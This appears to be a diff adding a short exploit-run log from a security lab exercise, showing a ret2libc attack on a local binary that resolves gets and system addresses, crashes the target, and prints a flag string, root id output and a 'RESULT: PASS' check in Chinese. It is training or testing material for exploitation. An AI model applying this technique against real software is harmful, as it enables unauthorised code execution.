@@ -1,0 +1,18 @@
+[*] gets@plt   = 0x8048460
+[*] system@plt = 0x8048490
+[*] buf2       = 0x804a080
+[x] Starting local process '/root/lab2/targets/ex2a/ret2libc2'
+[+] Starting local process '/root/lab2/targets/ex2a/ret2libc2': pid 9356
+[x] Receiving all data
+[x] Receiving all data: 0B
+[x] Receiving all data: 14B
+[x] Receiving all data: 53B
+[+] Receiving all data: Done (53B)
+[*] Process '/root/lab2/targets/ex2a/ret2libc2' stopped with exit code -11 (SIGSEGV) (pid 9356)
+R2L2_PWNED_42
+uid=0(root) gid=0(root) groups=0(root)
+
+
+==== 结论 ====
+gets 写字符串 + system 执行 : True
+RESULT: PASS
